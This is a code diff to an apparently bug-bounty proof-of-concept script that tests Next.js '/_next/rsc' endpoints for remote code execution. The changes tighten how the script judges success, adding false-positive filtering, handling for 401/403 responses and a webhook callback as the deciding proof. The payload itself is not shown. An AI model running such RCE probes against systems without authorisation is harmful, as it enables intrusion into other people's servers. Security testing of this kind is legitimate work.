@@ -239,34 +239,80 @@ def send_math_poc(target_url, endpoint='/_next/rsc', proxy=None, callback_url=No
         print(f"[+] Response Body Preview:")
         print(response.text[:500])
 
-        # Check if response contains calculation result
+        # Check if response indicates code execution
+        # IMPORTANT: Avoid false positives by checking for specific patterns
         result_found = False
-        if str(expected_result) in response.text:
-            result_found = True
-            print(f"\n[\033[91m!\033[0m] SUCCESS: Calculation result ({expected_result}) found in response!")
-            print(f"[\033[91m!\033[0m] This indicates code execution occurred on the server")
-        elif 'result' in response.text.lower() or 'calculation' in response.text.lower():
-            print(f"\n[?] Response may contain calculation result - review carefully")
-        else:
-            print(f"\n[!] Note: Calculation result not found in response")
-            print(f"[!] This may mean:")
-            print(f"    - Payload structure needs adjustment for this target")
-            print(f"    - Code execution didn't occur (target may be patched)")
-            print(f"    - Response format is different than expected")
+        false_positive_warning = False
 
-        # If callback provided, check for outbound request
+        # Strip out known false positive sources from the response
+        response_clean = response.text
+        # Remove marker (could contain digits)
+        response_clean = response_clean.replace(payload['marker'], '')
+        # Remove IP addresses (contain digits)
+        response_clean = re.sub(r'\d{1,3}\.\d{1,3}\.\d{1,3}\.\d{1,3}', '', response_clean)
+        # Remove timestamps/hex strings
+        response_clean = re.sub(r'[a-f0-9]{8,}', '', response_clean, flags=re.IGNORECASE)
+
+        # Look for the result in meaningful context
+        result_str = str(expected_result)
+        expression = payload['expression']
+
+        # Check for specific patterns that indicate actual execution
+        execution_patterns = [
+            f"= {result_str}",           # "= 7"
+            f"result: {result_str}",     # "result: 7"
+            f"result\":{result_str}",    # JSON: result":7
+            f"answer: {result_str}",     # "answer: 7"
+            f"{expression} = {result_str}",  # "5 + 2 = 7"
+            f"calculated: {result_str}", # "calculated: 7"
+        ]
+
+        for pattern in execution_patterns:
+            if pattern.lower() in response.text.lower():
+                result_found = True
+                print(f"\n[\033[91m!\033[0m] SUCCESS: Found execution indicator: '{pattern}'")
+                print(f"[\033[91m!\033[0m] This indicates code execution occurred on the server")
+                break
+
+        if not result_found:
+            # Check if raw result appears but warn about false positives
+            if result_str in response_clean:
+                print(f"\n[\033[93m?\033[0m] Result '{result_str}' found in response, but context unclear")
+                print(f"    [!] This could be a false positive - verify with callback")
+                false_positive_warning = True
+            else:
+                print(f"\n[*] Calculation result not found in response")
+                print(f"    This is expected - the payload structure is theoretical")
+                print(f"    Use callback verification for definitive proof")
+
+        # Handle non-200 responses appropriately
+        if response.status_code == 401:
+            print(f"\n[\033[93mWARNING\033[0m] 401 Unauthorized - endpoint requires authentication")
+            print(f"    [!] Code execution is UNLIKELY with 401 response")
+            print(f"    [!] Response may just be echoing request data")
+            result_found = False  # Override - 401 is not execution
+        elif response.status_code == 403:
+            print(f"\n[\033[93mWARNING\033[0m] 403 Forbidden - request was blocked (WAF?)")
+            result_found = False
+        elif response.status_code >= 500:
+            print(f"\n[\033[93mWARNING\033[0m] Server error ({response.status_code}) - may indicate payload issue")
+
+        # Callback is the DEFINITIVE proof
         if callback_url:
-            print(f"\n[*] Check {callback_url} for callback request")
-            print(f"[*] If callback received, code execution is confirmed")
-            print(f"[*] Wait 30-60 seconds before checking")
+            print(f"\n[\033[96mIMPORTANT\033[0m] Check callback for DEFINITIVE proof:")
+            print(f"    URL: {callback_url}")
+            print(f"    [!] If NO callback received = NO code execution")
+            print(f"    [!] Callback is the only reliable proof of RCE")
+            print(f"    [*] Wait 30-60 seconds, then check webhook.site")
 
         return {
             'status': response.status_code,
             'payload': payload,
             'expected_result': expected_result,
             'result_found': result_found,
+            'false_positive_warning': false_positive_warning,
             'response': response.text[:1000],
-            'vulnerable': result_found or response.status_code in [200, 400],
+            'vulnerable': result_found and response.status_code in [200],  # Only 200 with result = vulnerable
             'timestamp': timestamp,
             'public_ip': public_ip,
             'local_ip': local_ip,
@@ -384,18 +430,24 @@ This attempts to prove RCE by executing a harmless math operation on the server.
             print(f"Expected Result: {result['expected_result']}")
             print(f"Result Found in Response: {'YES' if result.get('result_found') else 'NO'}")
 
-        if result.get('result_found'):
-            print(f"\n[\033[91mCRITICAL\033[0m] CODE EXECUTION CONFIRMED")
-            print(f"[!] The server executed the calculation")
-            print(f"[!] This proves RCE capability")
-            print(f"\n[REPORT THIS TO THE BUG BOUNTY PROGRAM]")
-        elif result.get('vulnerable'):
-            print(f"\n[\033[93mWARNING\033[0m] Endpoint appears vulnerable but execution not confirmed")
-            print(f"[!] May need payload adjustment for this target")
+        if result.get('result_found') and result.get('vulnerable'):
+            print(f"\n[\033[91mCRITICAL\033[0m] CODE EXECUTION INDICATORS FOUND")
+            print(f"[!] Response contains execution patterns")
+            print(f"[!] VERIFY with callback before reporting")
+            print(f"\n[If callback received, REPORT TO BUG BOUNTY PROGRAM]")
+        elif result.get('false_positive_warning'):
+            print(f"\n[\033[93mWARNING\033[0m] Possible false positive detected")
+            print(f"[!] Result found but context unclear")
+            print(f"[!] Check callback - NO callback = NO execution")
         elif 'error' in result:
             print(f"\n[✗] Test failed: {result.get('status')}")
+        elif result.get('status') in [401, 403]:
+            print(f"\n[✗] Request rejected ({result.get('status')}) - NOT vulnerable via this endpoint")
+            print(f"    The response data is just echoed request info, not execution")
         else:
-            print(f"\n[✓] No code execution detected")
+            print(f"\n[*] No code execution detected")
+            print(f"    This is expected - actual exploitation requires specific Flight protocol payloads")
+            print(f"    The scanner detection + callback verification is sufficient for bug bounty")
 
         if args.output:
             with open(args.output, 'w') as f:
